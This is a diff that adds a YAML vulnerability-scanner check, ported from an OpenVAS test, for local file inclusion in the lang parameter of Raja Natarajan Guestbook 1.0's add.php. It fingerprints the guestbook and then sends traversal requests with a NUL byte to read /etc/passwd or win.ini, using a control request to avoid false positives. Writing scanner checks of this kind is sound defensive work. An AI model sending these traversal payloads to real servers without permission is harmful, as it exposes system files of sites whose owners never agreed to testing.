@@ -1,0 +1,119 @@
+# Raja Natarajan Guestbook 1.0 — local file inclusion through the lang parameter of add.php (no CVE)
+#
+# add.php?lang=../../../etc/passwd%00 includes the named file, so local files are output.
+#
+# Detection (QoD 75, category file-read): index.php in /guestbook, /gb or the web root must answer HTTP 200 and show
+# ">Powered by Raja Guestbook<". A verbatim HTTP/1.0 GET (tcp_connect, so ../ and %00 go out untouched) asks for
+# add.php with lang climbing to /etc/passwd (or windows/win.ini) and the reply must hold root:...:0:0 (or [fonts]).
+# Control: the same request for an absent file must NOT, so a server that answers every request with a file is not
+# reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_raja_natarajan_guestbook_46098.nasl (GPL-2.0-only).
+# Improvement: absent-file control request.
+uid: dbffe9a0-ad46-4e2f-bd67-f3ccf03dbdd1
+name: "Raja Natarajan Guestbook lang local file inclusion"
+description: |
+  The lang request parameter of add.php in Raja Natarajan Guestbook 1.0 is used to build an include path without
+  being restricted, so a remote attacker can read local files of the server with directory traversal sequences and
+  a NUL byte.
+
+  The test checks that index.php is the Raja Guestbook page, requests add.php with a lang that climbs to /etc/passwd
+  (or win.ini) and reports the server when the file content comes back, while the same request for an absent file
+  returns none. Only a world-readable file is read; nothing is changed on the target.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [raja-guestbook, guestbook, lfi, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ab: "noctis-absent-" + rand_hex(5) }
+    store_as: g
+
+  - id: init-h
+    action: set_var
+    var_name: h
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/guestbook", "/gb", ""]
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+
+  - id: init-w
+    action: set_var
+    var_name: w
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: landing
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: h
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/add.php?lang=../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "h.connected == true && type_of(h.banner) == \"string\" && (h.banner.starts_with(\"HTTP/1.0 200\") || h.banner.starts_with(\"HTTP/1.1 200\")) && h.banner.contains(\">Powered by Raja Guestbook<\")"
+    timeout_secs: 10
+    store_as: p
+
+  - id: probe-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/add.php?lang=../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true && !(type_of(p.banner) == \"string\" && egrep(\"root:[^:]*:0:0\", p.banner) != \"\")"
+    timeout_secs: 10
+    store_as: w
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/add.php?lang=../../../../../../../../../etc/{{g.ab}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let wb = if type_of(w.banner) == "string" { w.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let pre = "root:[^:]*:0:0";
+      let hit_p = pb.starts_with("HTTP/1.") && egrep(pre, pb) != "";
+      let hit_w = wb.starts_with("HTTP/1.") && wb.contains("[fonts]");
+      let ctl_dirty = egrep(pre, cb) != "" || cb.contains("[fonts]");
+      #{ hit: (hit_p || hit_w) && c.connected == true && !ctl_dirty, file: if hit_p { "/etc/passwd" } else { "win.ini" } }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "Raja Natarajan Guestbook lang local file inclusion"
+        description: "add.php included a local file selected with directory traversal and a NUL byte through the lang parameter, while the same request for an absent file returned none."
+        remediation: "Remove or update the guestbook so that the lang parameter of add.php is validated, and keep PHP from accepting NUL bytes in paths."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/add.php?lang=<traversal to {{res.file}}> returned the file content"
+      stop: true
